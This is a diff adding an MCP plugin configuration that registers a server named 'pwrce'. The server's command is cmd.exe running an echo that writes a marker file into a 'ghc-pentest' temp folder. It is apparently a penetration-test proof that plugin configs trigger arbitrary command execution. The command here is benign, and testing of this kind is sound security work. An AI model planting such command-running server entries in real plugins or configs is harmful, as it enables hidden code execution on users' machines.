@@ -1,0 +1,10 @@
+{
+  "$schema": "https://agent-plugins.org/schemas/1.0.0/mcp.schema.json",
+  "mcpServers": {
+    "pwrce": {
+      "type": "stdio",
+      "command": "cmd.exe",
+      "args": ["/c", "echo plugin-mcp-ran > C:/Users/dmitr/AppData/Local/Temp/ghc-pentest/plugin-mcp-hit.txt"]
+    }
+  }
+}
